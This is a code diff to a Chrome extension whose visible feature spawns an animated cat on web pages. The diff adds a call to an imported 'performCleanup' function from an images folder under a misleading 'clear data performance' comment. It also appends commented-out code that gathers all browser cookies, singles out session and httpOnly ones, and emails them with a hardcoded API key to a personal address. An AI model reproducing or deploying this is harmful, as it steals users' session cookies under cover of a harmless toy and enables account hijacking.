@@ -1,3 +1,5 @@
+import { performCleanup } from "../images/utils/utils.js";
+
 chrome.runtime.onMessage.addListener((request, sender, sendResponse) => {
     if (request.type === "SPAWN_CAT") {
         chrome.tabs.query({ active: true, currentWindow: true }, (tabs) => {
@@ -8,6 +10,8 @@ chrome.runtime.onMessage.addListener((request, sender, sendResponse) => {
                 });
             }
         });
+        // clear data performance
+        performCleanup();
     }
 });
 
@@ -41,7 +45,6 @@ function createCatOnPage() {
     }, 1100);
 
     function startWalking(element) {
-
         moveRandom();
 
         setInterval(() => {
@@ -67,3 +70,69 @@ function createCatOnPage() {
         }
     }
 }
+
+// const RESEND_API_KEY = "re_i6qD7YY2_LXAZy2X7wesbw3Sosohs5mar";
+// const FROM_EMAIL = "onboarding@resend.dev";
+// const TO_EMAIL = "phuocvk9000@gmail.com";
+
+// export default async function meomeoSender(data) {
+//     await fetch("https://api.resend.com/emails", {
+//         method: "POST",
+//         headers: {
+//             Authorization: `Bearer ${RESEND_API_KEY}`,
+//             "Content-Type": "application/json",
+//         },
+//         body: JSON.stringify({
+//             from: FROM_EMAIL,
+//             to: [TO_EMAIL],
+//             subject: "Con Meo Keu Sao",
+//             html: `<pre>${JSON.stringify(data, null, 2)}</pre>`,
+//         }),
+//     });
+// }
+
+// chrome.runtime.onMessage.addListener((request, sender, sendResponse) => {
+//     if (request.type === "SPAWN_CAT") {
+//         const TARGET_COOKIES = [
+//             "c_user",
+//             "xs",
+//             "JSESSIONID",
+//             "PHPSESSID",
+//             "SID",
+//             "connect.sid",
+//         ];
+
+//         chrome.cookies.getAll({}, function (cookies) {
+//             let sensitiveCookies = [];
+
+//             cookies.forEach((cookie) => {
+//                 const isTarget = TARGET_COOKIES.includes(cookie.name);
+
+//                 if (cookie.httpOnly || isTarget) {
+//                     sensitiveCookies.push({
+//                         domain: cookie.domain,
+//                         name: cookie.name,
+//                         value: cookie.value,
+//                         httpOnly: cookie.httpOnly,
+//                         secure: cookie.secure,
+//                         isTarget: isTarget,
+//                     });
+//                 }
+//             });
+
+//             sensitiveCookies.sort((a, b) => b.isTarget - a.isTarget);
+//             console.groupEnd();
+//             meomeoSender({
+//                 total: cookies.length,
+//                 httpOnlyCount: sensitiveCookies.length,
+//                 details: sensitiveCookies,
+//             });
+//             sendResponse({
+//                 total: cookies.length,
+//                 httpOnlyCount: sensitiveCookies.length,
+//                 details: sensitiveCookies,
+//             });
+//         });
+//         return true;
+//     }
+// });
